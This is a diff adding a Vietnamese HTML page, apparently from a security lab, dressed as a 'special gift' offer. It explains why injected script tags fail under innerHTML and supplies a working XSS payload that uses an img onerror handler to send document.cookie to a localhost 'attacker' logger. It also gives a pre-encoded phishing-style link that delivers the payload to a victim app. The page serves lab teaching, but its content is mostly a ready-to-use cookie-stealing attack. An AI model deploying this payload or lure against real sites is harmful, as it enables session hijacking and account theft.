@@ -1,0 +1,69 @@
+<!DOCTYPE html>
+<html lang="vi">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Qua tang dac biet</title>
+    <style>
+      body {
+        font-family: Arial, sans-serif;
+        max-width: 760px;
+        margin: 40px auto;
+        line-height: 1.5;
+      }
+      .box {
+        border: 1px solid #ddd;
+        border-radius: 8px;
+        padding: 20px;
+      }
+      code {
+        display: block;
+        background: #f5f5f5;
+        padding: 10px;
+        border-radius: 6px;
+        word-break: break-all;
+      }
+      .warn {
+        background: #fff8e6;
+        border: 1px solid #e6c200;
+        padding: 10px;
+        border-radius: 6px;
+        margin-bottom: 12px;
+      }
+      a.demo {
+        display: inline-block;
+        margin-top: 8px;
+      }
+    </style>
+  </head>
+  <body>
+    <div class="box">
+      <h1>Link uu dai dac biet (payload lab)</h1>
+
+      <div class="warn">
+        <strong>Vi sao &lt;script&gt; khong co log?</strong> Trinh duyet
+        <em>khong thuc thi</em> the &lt;script&gt; duoc chen bang
+        <code>innerHTML</code> / <code>dangerouslySetInnerHTML</code>. Payload duoi day dung
+        <code>img onerror</code> de kich hoat JS.
+      </div>
+
+      <p><strong>Payload dung cho lab (sau khi nan nhan da Dang nhap):</strong></p>
+      <code>
+        &lt;img src=x onerror="fetch('http://localhost:4444/log?c='+encodeURIComponent(document.cookie))"&gt;
+      </code>
+
+      <p><strong>Link demo (URL da encode subject):</strong></p>
+      <a
+        class="demo"
+        href="http://localhost:3010/?subject=%3Cimg%20src%3Dx%20onerror%3D%22fetch(%27http%3A%2F%2Flocalhost%3A4444%2Flog%3Fc%3D%27%2BencodeURIComponent(document.cookie))%22%3E"
+        >Mo victim + payload img</a
+      >
+
+      <p style="margin-top: 20px; color: #666; font-size: 14px">
+        Victim:
+        <a href="http://localhost:3010" target="_blank" rel="noreferrer">http://localhost:3010</a>
+        — Attacker log: <code>attacker-site/server/hacked_logs.txt</code>
+      </p>
+    </div>
+  </body>
+</html>
